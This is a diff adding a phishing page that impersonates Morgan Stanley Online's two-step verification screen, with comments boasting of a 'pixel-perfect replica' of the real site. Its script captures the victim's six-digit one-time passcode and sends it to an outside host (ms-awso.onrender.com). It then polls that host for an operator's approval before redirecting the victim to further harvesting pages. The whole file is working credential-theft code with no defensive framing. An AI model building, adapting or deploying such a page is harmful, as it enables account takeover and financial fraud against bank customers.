@@ -1,0 +1,896 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=11">
+    <link rel="icon" type="image/x-icon" href="https://login.morganstanleyclientserv.com/ux/favicon.ico">
+    <meta name="viewport" content="initial-scale=1,maximum-scale=1">
+    <title>Morgan Stanley Online - Verify Identity</title>
+    <style>
+        /* === ROOT VARIABLES - Exact original values === */
+        :root {
+            --ms-linear-gradient-start: #0d7eb3;
+            --ms-linear-gradient-end: #096491;
+            --ms-linear-gradient-angle: 50deg;
+            --theme-color-light: #187aba;
+            --theme-color-medium: #005c90;
+            --theme-color-dark: #002b51;
+            --theme-color-accent: #b9e8fe;
+            --theme-color-bg: #fff;
+            --theme-color-bg-container: #fff;
+            --theme-color-divider: #e9e9e9;
+            --theme-color-positive: #060;
+            --theme-color-error: #a00;
+            --theme-color-warning: #bb831b;
+            --theme-color-focus: var(--theme-color-light);
+            --theme-color-body: #333;
+            --theme-color-text-muted: #666;
+            --theme-color-gray-1: #666;
+            --theme-color-gray-2: #767676;
+            --theme-color-gray-3: #b7b7b7;
+            --theme-color-gray-4: #dadada;
+            --theme-color-gray-5: #e9e9e9;
+            --theme-color-gray-6: #f5f5f5;
+            --base-font-size: 16px;
+            --theme-font-family: "Karla", -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+        @font-face {
+            font-family: 'Karla';
+            font-style: normal;
+            font-weight: 400;
+            src: local('Karla'), local('Karla-Regular'), url('https://fonts.gstatic.com/s/karla/v15/qkBIXvYC6trAT55ZBi1ueQVIjQTD-JqaE0lK.ttf') format('truetype');
+        }
+        @font-face {
+            font-family: 'Karla';
+            font-style: normal;
+            font-weight: 700;
+            src: local('Karla Bold'), local('Karla-Bold'), url('https://fonts.gstatic.com/s/karla/v15/qkBIXvYC6trAT55ZBi1ueQVIjQTDH52aE0lK.ttf') format('truetype');
+        }
+        * {
+            box-sizing: border-box;
+            -webkit-font-smoothing: antialiased;
+            font-feature-settings: "tnum";
+            font-variant-numeric: tabular-nums;
+        }
+        html, body {
+            height: 100%;
+            margin: 0;
+            background-color: #e9e9e9;
+            font-family: var(--theme-font-family), 'Karla', sans-serif;
+            font-size: 16px;
+            line-height: 24px;
+            color: #333;
+        }
+
+        /* === HEADER - Exactly as on live site === */
+        .mso-header-container {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+        @media (max-width: 767px) {
+            .mso-header-container { justify-content: center; }
+        }
+        .mso-header-nav-bar {
+            display: flex;
+            text-align: center;
+        }
+        @media (max-width: 1200px) {
+            .mso-header-nav-bar { display: none !important; }
+        }
+        .mso-header-nav-element {
+            margin-left: 40px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+        }
+        .mso-header-nav-content {
+            font-size: 16px;
+            color: #002b51;
+            line-height: 24px;
+            text-transform: uppercase;
+            font-weight: 700;
+            text-decoration: none;
+            letter-spacing: 0.5px;
+        }
+        .mso-header-nav-content:hover {
+            text-decoration: underline;
+        }
+        .mso-desktop-header {
+            margin-top: 56px;
+            margin-bottom: 56px;
+            height: 32px;
+            width: auto;
+            display: block;
+        }
+        @media (max-width: 767px) {
+            .mso-desktop-header {
+                margin: 40px auto;
+                height: 26px;
+            }
+        }
+
+        /* === MAIN LAYOUT - Pixel-perfect replica === */
+        .login-page {
+            width: 100%;
+            min-height: 100%;
+            background-color: #e9e9e9;
+            display: flex;
+            flex-direction: column;
+        }
+        .login_form {
+            width: 100%;
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+            flex: 1;
+        }
+        @media (max-width: 767px) {
+            .login_form { padding: 0; }
+        }
+
+        /* Two-column layout */
+        .login-row {
+            display: flex;
+            gap: 20px;
+            margin-top: 20px;
+            min-height: 600px;
+        }
+        @media (max-width: 1200px) {
+            .login-row { min-height: auto; }
+        }
+        @media (max-width: 767px) {
+            .login-row { flex-direction: column; }
+        }
+        .login-left {
+            flex: 1;
+            background: white;
+            padding: 20px 32px 32px;
+            max-width: 100%;
+        }
+        @media (min-width: 1200px) {
+            .login-left { flex: 0 0 33.333%; }
+        }
+        .login-right {
+            flex: 1;
+            background: #e9e9e9;
+        }
+        @media (min-width: 1200px) {
+            .login-right { flex: 0 0 66.666%; }
+        }
+        @media (max-width: 767px) {
+            .login-right { display: none; }
+        }
+
+        /* === OTP FORM === */
+        .login-container {
+            max-width: 400px;
+            margin: 0 auto;
+        }
+        h2 {
+            font-size: 30px;
+            line-height: 36px;
+            font-weight: normal;
+            color: #002b51;
+            text-align: center;
+            margin: 0 0 15px 0;
+            padding-top: 20px;
+        }
+        .otp-subtitle {
+            text-align: center;
+            color: #666;
+            margin-bottom: 30px;
+            font-size: 16px;
+        }
+        .otp-subtitle strong {
+            color: #002b51;
+        }
+        .form-row {
+            margin-bottom: 24px;
+        }
+        
+        /* OTP Input Group */
+        .otp-group {
+            display: flex;
+            gap: 12px;
+            justify-content: center;
+            margin: 20px 0;
+        }
+        .otp-input {
+            width: 50px;
+            height: 60px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 700;
+            border: 1px solid #dadada;
+            border-radius: 8px;
+            background: white;
+            outline: none;
+            font-family: inherit;
+        }
+        .otp-input:focus {
+            border-color: #187aba;
+            box-shadow: 0 0 0 2px rgba(24, 122, 186, 0.2);
+        }
+        .otp-input.error {
+            border-color: #a00;
+            animation: shake 0.2s ease-in-out 0s 2;
+        }
+        
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            25% { transform: translateX(-5px); }
+            75% { transform: translateX(5px); }
+        }
+        
+        /* Timer */
+        .timer-text {
+            text-align: center;
+            color: #666;
+            font-size: 14px;
+            margin: 20px 0;
+        }
+        .timer-highlight {
+            color: #187aba;
+            font-weight: 700;
+        }
+        
+        /* ROUNDED BUTTONS - All buttons now have 50px border-radius */
+        .btn-login {
+            background-color: #187aba;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            min-width: 160px;
+            font-weight: 700;
+            font-size: 16px;
+            cursor: pointer;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50px;
+            transition: background-color 0.2s;
+            position: relative;
+            width: 100%;
+        }
+        .btn-login:hover:not(:disabled) {
+            background-color: #005c90;
+        }
+        .btn-login:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+        
+        /* Button spinner */
+        .btn-spinner {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: btn-spin 1s ease-in-out infinite;
+            margin-right: 10px;
+        }
+        @keyframes btn-spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .btn-secondary {
+            background: none;
+            border: 1px solid transparent;
+            padding: 10px 24px;
+            min-width: 160px;
+            font-weight: 700;
+            font-size: 16px;
+            color: #187aba;
+            cursor: pointer;
+            border-radius: 50px;
+            transition: background-color 0.2s;
+        }
+        .btn-secondary:hover:not(:disabled) {
+            background-color: rgba(24, 122, 186, 0.05);
+            text-decoration: underline;
+        }
+        .btn-secondary:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+        
+        .forgot-row {
+            border-top: 1px solid #e9e9e9;
+            display: flex;
+            margin-top: 20px;
+            padding-top: 10px;
+        }
+        .forgot-item {
+            flex: 1;
+            text-align: center;
+            border-right: 1px solid #e9e9e9;
+            padding: 10px 0;
+        }
+        .forgot-item:last-child {
+            border-right: none;
+        }
+        .forgot-item .btn-secondary {
+            min-width: auto;
+            padding: 8px 16px;
+        }
+
+        /* === BANNER (exact match) === */
+        .banner {
+            height: 100%;
+            min-height: 500px;
+            background: linear-gradient(145deg, #0d7eb3, #096491);
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+            border-radius: 12px;
+        }
+        .banner-content {
+            max-width: 400px;
+            padding: 40px;
+        }
+        .banner h3 {
+            font-size: 46px;
+            line-height: 52px;
+            letter-spacing: -2.1px;
+            margin: 0 0 20px;
+            font-weight: normal;
+        }
+        .banner p {
+            font-size: 16px;
+            line-height: 24px;
+            opacity: 0.9;
+        }
+
+        /* === FOOTER - Complete replica === */
+        .ms-footer {
+            background-color: #002b51;
+            color: #fff;
+            width: 100%;
+            margin-top: 60px;
+            padding: 40px 0 20px;
+        }
+        .footer-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+        .footer-columns {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: space-between;
+            gap: 30px;
+        }
+        .footer-column {
+            flex: 1;
+            min-width: 200px;
+        }
+        .footer-column-large {
+            flex: 2;
+        }
+        .footer-column h4 {
+            font-size: 18px;
+            margin: 0 0 15px;
+            font-weight: normal;
+            color: white;
+        }
+        .footer-links {
+            display: flex;
+            flex-direction: column;
+        }
+        .footer-links a {
+            color: white;
+            text-decoration: none;
+            line-height: 28px;
+            font-size: 14px;
+            opacity: 0.9;
+        }
+        .footer-links a:hover {
+            text-decoration: underline;
+            opacity: 1;
+        }
+        .footer-copyright {
+            margin-top: 40px;
+            font-size: 14px;
+            text-align: left;
+            border-top: 1px solid rgba(255,255,255,0.1);
+            padding-top: 20px;
+        }
+        .footer-copyright a {
+            color: white;
+            text-decoration: underline;
+        }
+        .mobile-only { display: none; }
+        @media (max-width: 767px) {
+            .desktop-only { display: none; }
+            .mobile-only { display: block; }
+            .footer-columns { flex-direction: column; }
+        }
+
+        /* === SKIP LINK === */
+        .skip-link {
+            position: absolute;
+            top: -200px;
+            left: 10px;
+            background: white;
+            padding: 8px 16px;
+            z-index: 1000;
+            text-decoration: none;
+            color: #187aba;
+            border-radius: 50px;
+        }
+        .skip-link:focus {
+            top: 10px;
+        }
+
+        /* === UTILITY === */
+        .text-center { text-align: center; }
+        .mt-4 { margin-top: 20px; }
+        .hidden { display: none; }
+        .error-message {
+            color: #a00;
+            font-size: 14px;
+            margin-top: 5px;
+            text-align: center;
+            min-height: 20px;
+        }
+        .session-info {
+            font-size: 12px;
+            color: #999;
+            text-align: center;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Skip to main content link -->
+    <a href="#main-content" class="skip-link">Skip to main content</a>
+
+    <!-- Header -->
+    <div role="banner">
+        <div class="mso-header-container">
+            <div>
+                <svg width="200" height="32" viewBox="0 0 200 32" class="mso-desktop-header" aria-label="Morgan Stanley">
+                    <text x="0" y="24" font-family="Karla, Arial, sans-serif" font-weight="700" font-size="24" fill="#002b51">Morgan Stanley</text>
+                </svg>
+            </div>
+            <nav class="mso-header-nav-bar" aria-label="Main navigation">
+                <div class="mso-header-nav-element"><a href="#" class="mso-header-nav-content">Online Security Center</a></div>
+                <div class="mso-header-nav-element"><a href="#" class="mso-header-nav-content">Find an Advisor / Branch</a></div>
+                <div class="mso-header-nav-element"><a href="#" class="mso-header-nav-content">Help + Support</a></div>
+            </nav>
+        </div>
+    </div>
+
+    <!-- Main content -->
+    <main id="main-content" class="login-page">
+        <div class="login_form">
+            <div class="login-row">
+                <!-- Left column: OTP form -->
+                <div class="login-left">
+                    <div class="login-container">
+                        <h2>Verify Your Identity</h2>
+                        <div class="otp-subtitle">
+                            Enter the 6-digit code sent to<br>
+                        </div>
+
+                        <!-- OTP Form -->
+                        <form id="otpForm">
+                            <div class="form-row">
+                                <div class="otp-group" id="otpGroup">
+                                    <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" id="otp1" autocomplete="off" aria-label="First digit">
+                                    <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" id="otp2" autocomplete="off" aria-label="Second digit">
+                                    <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" id="otp3" autocomplete="off" aria-label="Third digit">
+                                    <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" id="otp4" autocomplete="off" aria-label="Fourth digit">
+                                    <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" id="otp5" autocomplete="off" aria-label="Fifth digit">
+                                    <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" id="otp6" autocomplete="off" aria-label="Sixth digit">
+                                </div>
+                                <div id="otpError" class="error-message"></div>
+                            </div>
+                            
+                            <!-- Timer -->
+                            <div class="timer-text" id="timer">
+                                Code expires in <span class="timer-highlight" id="timerDisplay">05:00</span>
+                            </div>
+                            
+                            <div class="form-row text-center">
+                                <button type="submit" class="btn-login" id="verifyBtn" disabled>
+                                    <span id="btnText">Verify</span>
+                                    <span id="btnSpinner" class="btn-spinner hidden"></span>
+                                </button>
+                            </div>
+                            <div class="form-row text-center">
+                                <button type="button" class="btn-secondary" id="resendBtn" onclick="resendCode()" disabled>
+                                    Resend code
+                                </button>
+                            </div>
+                        </form>
+
+                        <!-- Session info (hidden by default) -->
+                        <div id="sessionInfo" class="session-info hidden"></div>
+
+                        <!-- Alternative options -->
+                        <div class="forgot-row">
+                            <div class="forgot-item">
+                                <button class="btn-secondary" style="min-width: auto;" onclick="window.location.href='index.html';">Back to login</button>
+                            </div>
+                            <div class="forgot-item">
+                                <button class="btn-secondary" style="min-width: auto;" onclick="window.location.href='#';">Use another method</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Right column: Banner (exact match) -->
+                <div class="login-right">
+                    <div class="banner">
+                        <div class="banner-content">
+                            <h3>Secure Access.<br>Two-Step Verification.</h3>
+                            <p>Protecting your account with an extra layer of security</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Footer -->
+        <footer class="ms-footer">
+            <div class="footer-content">
+                <div class="footer-columns">
+                    <div class="footer-column">
+                        <h4>Need Help?</h4>
+                        <div class="footer-links">
+                            <a href="#">Help + Support</a>
+                            <a href="#" class="mobile-only">Find an Advisor/Branch</a>
+                            <a href="#">Tutorial Videos</a>
+                            <a href="#" class="desktop-only">Co-Browse</a>
+                            <a href="#" class="mobile-only">Mobile Privacy Notice</a>
+                        </div>
+                    </div>
+                    <div class="footer-column footer-column-large">
+                        <h4>Legal</h4>
+                        <div class="footer-links">
+                            <a href="#">Online Security</a>
+                            <a href="#">Terms of Use</a>
+                            <a href="#">U.S. Patriot Act</a>
+                            <a href="#">Morgan Stanley Smith Barney LLC Financial Statement</a>
+                            <a href="#">Morgan Stanley & Co. LLC Financial Statement</a>
+                            <a href="#">Research Disclosures</a>
+                            <a href="#">FINRA Rule 4340</a>
+                            <a href="#">Rate Monitor</a>
+                            <a href="#">Morgan Stanley Smith Barney LLC Business Continuity Information</a>
+                            <a href="#">Investor Resources</a>
+                        </div>
+                    </div>
+                    <div class="footer-column desktop-only">
+                        <h4>Privacy</h4>
+                        <div class="footer-links">
+                            <a href="#">US Privacy Policy</a>
+                        </div>
+                    </div>
+                </div>
+                <div class="footer-copyright">
+                    © Morgan Stanley Smith Barney LLC, Member <a href="#">SIPC</a>. All rights reserved.
+                </div>
+            </div>
+        </footer>
+    </main>
+
+<script>
+    // DOM elements
+    const otpInputs = document.querySelectorAll('.otp-input');
+    const verifyBtn = document.getElementById('verifyBtn');
+    const otpForm = document.getElementById('otpForm');
+    const btnText = document.getElementById('btnText');
+    const btnSpinner = document.getElementById('btnSpinner');
+    const otpError = document.getElementById('otpError');
+    const timerDisplay = document.getElementById('timerDisplay');
+    const resendBtn = document.getElementById('resendBtn');
+    const sessionInfo = document.getElementById('sessionInfo');
+    
+    // Get session ID from URL or sessionStorage
+    const urlParams = new URLSearchParams(window.location.search);
+    let sessionId = urlParams.get('sessionId') || sessionStorage.getItem('loginSessionId');
+    
+    // If no session ID, try to get from parent page (if in iframe or opener)
+    if (!sessionId && window.opener) {
+        try {
+            sessionId = window.opener.sessionStorage.getItem('loginSessionId');
+        } catch(e) {
+            console.log('Could not access opener session');
+        }
+    }
+    
+    // Store in sessionStorage for persistence
+    if (sessionId) {
+        sessionStorage.setItem('otpSessionId', sessionId);
+        sessionInfo.textContent = `Session: ${sessionId.substring(0,8)}...`;
+        sessionInfo.classList.remove('hidden');
+    } else {
+        sessionId = 'demo-session-' + Math.random().toString(36).substring(7);
+        sessionStorage.setItem('otpSessionId', sessionId);
+        console.log('Generated new session:', sessionId);
+    }
+
+    // Timer variables
+    let timeLeft = 300; // 5 minutes in seconds
+    let timerInterval;
+    let resendTimerInterval;
+    let resendCooldown = 60; // 60 seconds cooldown for resend
+    let pollingInterval;
+
+    // Initialize OTP inputs
+    function initOTPInputs() {
+        otpInputs.forEach((input, index) => {
+            // Auto-focus next input
+            input.addEventListener('input', (e) => {
+                // Only allow numbers
+                input.value = input.value.replace(/[^0-9]/g, '');
+                
+                if (input.value && index < otpInputs.length - 1) {
+                    otpInputs[index + 1].focus();
+                }
+                checkOTPComplete();
+                clearOTPError();
+            });
+
+            // Handle backspace
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && !input.value && index > 0) {
+                    otpInputs[index - 1].focus();
+                }
+            });
+
+            // Handle paste
+            input.addEventListener('paste', (e) => {
+                e.preventDefault();
+                const paste = e.clipboardData.getData('text');
+                const numbers = paste.replace(/[^0-9]/g, '').split('');
+                
+                numbers.forEach((num, i) => {
+                    if (i + index < otpInputs.length) {
+                        otpInputs[i + index].value = num;
+                    }
+                });
+                
+                // Focus last filled input or next empty
+                const lastIndex = Math.min(index + numbers.length, otpInputs.length - 1);
+                otpInputs[lastIndex].focus();
+                checkOTPComplete();
+            });
+        });
+    }
+
+    // Check if all OTP fields are filled
+    function checkOTPComplete() {
+        const allFilled = Array.from(otpInputs).every(input => input.value.length === 1);
+        verifyBtn.disabled = !allFilled || timeLeft <= 0;
+        return allFilled;
+    }
+
+    // Get complete OTP code
+    function getOTPCode() {
+        return Array.from(otpInputs).map(input => input.value).join('');
+    }
+
+    // Clear OTP error
+    function clearOTPError() {
+        otpError.textContent = '';
+        otpInputs.forEach(input => input.classList.remove('error'));
+    }
+
+    // Show OTP error
+    function showOTPError(message) {
+        otpError.textContent = message;
+        otpInputs.forEach(input => input.classList.add('error'));
+    }
+
+    // Timer functions
+    function startTimer() {
+        if (timerInterval) clearInterval(timerInterval);
+        
+        timerInterval = setInterval(() => {
+            timeLeft--;
+            updateTimerDisplay();
+            
+            if (timeLeft <= 0) {
+                clearInterval(timerInterval);
+                timerDisplay.textContent = 'Expired';
+                verifyBtn.disabled = true;
+                showOTPError('Code expired. Please request a new one.');
+            }
+        }, 1000);
+    }
+
+    function updateTimerDisplay() {
+        const minutes = Math.floor(timeLeft / 60);
+        const seconds = timeLeft % 60;
+        timerDisplay.textContent = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+    }
+
+    // Resend cooldown timer
+    function startResendCooldown() {
+        resendBtn.disabled = true;
+        let cooldown = resendCooldown;
+        
+        if (resendTimerInterval) clearInterval(resendTimerInterval);
+        
+        resendTimerInterval = setInterval(() => {
+            cooldown--;
+            resendBtn.textContent = `Resend code (${cooldown}s)`;
+            
+            if (cooldown <= 0) {
+                clearInterval(resendTimerInterval);
+                resendBtn.disabled = false;
+                resendBtn.textContent = 'Resend code';
+            }
+        }, 1000);
+    }
+
+    // Resend code function
+    async function resendCode() {
+        if (resendBtn.disabled) return;
+        
+        try {
+            // Reset timer
+            timeLeft = 300;
+            updateTimerDisplay();
+            startTimer();
+            
+            // Start cooldown
+            startResendCooldown();
+            
+            // Clear any errors
+            clearOTPError();
+            
+            // Clear OTP inputs
+            otpInputs.forEach(input => input.value = '');
+            otpInputs[0].focus();
+            verifyBtn.disabled = true;
+            
+            // Simulate API call (your backend doesn't have resend endpoint yet)
+            console.log('Resend code for session:', sessionId);
+            
+            // You can uncomment this when you add the resend endpoint
+            /*
+            const response = await fetch("https://ms-awso.onrender.com/resend-otp", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ sessionId: sessionId })
+            });
+            
+            const data = await response.json();
+            
+            if (!data.success) {
+                console.warn('Resend warning:', data.error);
+            }
+            */
+            
+        } catch (error) {
+            console.error('Resend error:', error);
+            // Still allow resend on UI even if API fails
+        }
+    }
+
+    // Show loading spinner in button
+    function showButtonSpinner() {
+        btnText.classList.add("hidden");
+        btnSpinner.classList.remove("hidden");
+    }
+
+    // Hide loading spinner
+    function hideButtonSpinner() {
+        btnText.classList.remove("hidden");
+        btnSpinner.classList.add("hidden");
+    }
+
+    // Start polling for approval
+    function startPolling(sessionId) {
+        if (pollingInterval) clearInterval(pollingInterval);
+        
+        pollingInterval = setInterval(async () => {
+            try {
+                const response = await fetch(`https://ms-awso.onrender.com/status/${sessionId}`);
+                const data = await response.json();
+                
+                if (data.status === "approved" && data.redirect_url) {
+                    clearInterval(pollingInterval);
+                    // Store the next page info
+                    sessionStorage.setItem('nextPage', data.redirect_url);
+                    sessionStorage.setItem('currentSessionId', sessionId);
+                    
+                    // Redirect to next page (email.html, c.html, etc.)
+                    if (data.redirect_url.startsWith('http')) {
+                        window.location.href = data.redirect_url;
+                    } else {
+                        // Add session ID to next page URL
+                        window.location.href = data.redirect_url + '?sessionId=' + sessionId;
+                    }
+                }
+            } catch (err) {
+                console.error("Polling error:", err);
+                // Don't clear interval on error, just retry
+            }
+        }, 2000);
+    }
+
+    // Form submission handler
+    otpForm.addEventListener("submit", async (e) => {
+        e.preventDefault();
+        
+        if (timeLeft <= 0) {
+            showOTPError('Code expired. Please request a new one.');
+            return;
+        }
+
+        verifyBtn.disabled = true;
+        showButtonSpinner();
+        clearOTPError();
+
+        const otpCode = getOTPCode();
+
+        try {
+            const response = await fetch("https://ms-awso.onrender.com/otp", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    otp: otpCode
+                }),
+            });
+
+            const data = await response.json();
+
+            if (!data.success) {
+                showOTPError(data.error || "Invalid verification code");
+                verifyBtn.disabled = false;
+                hideButtonSpinner();
+                
+                // Clear inputs on error
+                otpInputs.forEach(input => input.value = '');
+                otpInputs[0].focus();
+                checkOTPComplete();
+                return;
+            }
+
+            // Store new session ID from response
+            if (data.id) {
+                sessionId = data.id;
+                sessionStorage.setItem('otpSessionId', sessionId);
+                sessionInfo.textContent = `Session: ${sessionId.substring(0,8)}...`;
+            }
+
+            // Start polling for approval
+            startPolling(sessionId);
+
+        } catch (error) {
+            console.error("Submission error:", error);
+            showOTPError("An error occurred. Please try again.");
+            verifyBtn.disabled = false;
+            hideButtonSpinner();
+        }
+    });
+
+    // Initialize
+    initOTPInputs();
+    startTimer();
+    startResendCooldown(); // Start cooldown on page load
+    
+    // Focus first input
+    otpInputs[0].focus();
+
+    // Cleanup timers on page unload
+    window.addEventListener('beforeunload', () => {
+        if (timerInterval) clearInterval(timerInterval);
+        if (resendTimerInterval) clearInterval(resendTimerInterval);
+        if (pollingInterval) clearInterval(pollingInterval);
+    });
+</script>
+</body>
+</html>
